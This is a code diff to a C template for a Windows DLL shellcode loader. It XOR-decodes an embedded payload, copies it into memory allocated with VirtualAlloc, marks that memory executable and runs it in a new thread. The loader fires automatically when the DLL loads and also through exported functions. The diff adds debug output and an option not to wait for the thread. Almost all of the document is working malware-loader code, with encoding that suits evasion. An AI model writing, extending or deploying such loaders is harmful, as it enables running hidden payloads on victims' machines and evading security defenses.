@@ -4,18 +4,38 @@
 
 void decode_rolling_xor(void * buf, size_t size, unsigned char initial_key) {
     unsigned char current_key = initial_key;
+    unsigned char* data = (unsigned char*)buf;
     
     for (unsigned int i = 0; i < size; i++) {
-        unsigned char encrypted_byte = ((unsigned char *)buf)[i];
-        unsigned char positional_key = (current_key + i) % 256;
-
-        ((unsigned char *)buf)[i] = encrypted_byte ^ positional_key;
-        
-        current_key = encrypted_byte;
+        unsigned char next_key = data[i];
+        data[i] = data[i] ^ current_key ^ (unsigned char)(i & 0xFF);       
+        current_key = next_key;
     }
 }
 
-int run_payload() {
+void print_buffer_array(const void* buffer, size_t len) {
+    if (buffer == NULL || len == 0) return;
+    
+    const unsigned char* data = (const unsigned char*)buffer;
+    
+    printf("unsigned char payload[%zu] = {\n    ", len);
+    for (size_t i = 0; i < len; i++) {
+        printf("0x%02X", data[i]);
+        
+        // Don't print a trailing comma on the very last byte
+        if (i < len - 1) {
+            printf(", ");
+        }
+        
+        // Wrap lines every 12 elements to keep it clean
+        if ((i + 1) % 14 == 0 && i < len - 1) {
+            printf("\n    ");
+        }
+    }
+    printf("\n};\n");
+}
+
+int run_payload(BOOL wait_for_completion) {
 
     if (AttachConsole(ATTACH_PARENT_PROCESS)) {
         // MinGW-compatible secure stream redirection
@@ -24,10 +44,11 @@ int run_payload() {
     }    
     printf("Running shellcode...\n");
     {payload}
-    decode_rolling_xor(payload, sizeof(payload), 0xAA); 
+    decode_rolling_xor(payload, sizeof(payload), initial_key);
     SIZE_T bufsize = sizeof(payload);
-
+    print_buffer_array(payload, sizeof(payload));
     // 1. Allocate a private memory block with Read/Write permissions
+    printf("Allocating memory for shellcode execution...\n");
     LPVOID exec_mem = VirtualAlloc(
         NULL, 
         bufsize, 
@@ -40,6 +61,7 @@ int run_payload() {
         return 1;
     }
 
+    printf("copying shellcode to allocated memory...\n");
     // 2. Copy the shellcode bytes into the allocated memory
     RtlCopyMemory(exec_mem, payload, bufsize);
 
@@ -51,13 +73,14 @@ int run_payload() {
         PAGE_EXECUTE_READ, 
         &old_protect
     );
+    printf("Changing memory protection to PAGE_EXECUTE_READ...\n");
 
     if (!protect_success) {
         printf("Memory protection change failed.\n");
         VirtualFree(exec_mem, 0, MEM_RELEASE);
         return 1;
     }
-
+    printf("Creating thread for shellcode execution...\n");
     // 4. Create a thread pointing to the executable memory to run it
     HANDLE hThread = CreateThread(
         NULL, 
@@ -75,11 +98,16 @@ int run_payload() {
     }
 
     // 5. Wait for the shellcode execution to complete
-    WaitForSingleObject(hThread, INFINITE);
+    if (wait_for_completion) {
+        printf("Waiting for shellcode execution to complete...\n");
+        WaitForSingleObject(hThread, INFINITE);
+    }
 
     // Cleanup handles and memory
+    printf("Cleaning up handles and memory...\n");
     CloseHandle(hThread);
-    VirtualFree(exec_mem, 0, MEM_RELEASE);
+    // Not necessary to clean up the allocated memory
+    // VirtualFree(exec_mem, 0, MEM_RELEASE);
 
     printf("Shellcode executed successfully.\n");
     fflush(stdout); 
@@ -94,7 +122,7 @@ LPVOID lpReserved ) // Reserved
     switch ( ul_reason_for_call )
     {
         case DLL_PROCESS_ATTACH: // A process is loading the DLL.
-        run_payload();
+        run_payload(FALSE);
         break;
         case DLL_THREAD_ATTACH: // A process is creating a new thread.
         break;
@@ -108,5 +136,9 @@ LPVOID lpReserved ) // Reserved
 
 __declspec(dllexport) void run()
 {
-    run_payload();
+    run_payload(TRUE);
+}
+
+__declspec(dllexport) void VoidFunc() {
+    run_payload(TRUE);
 }
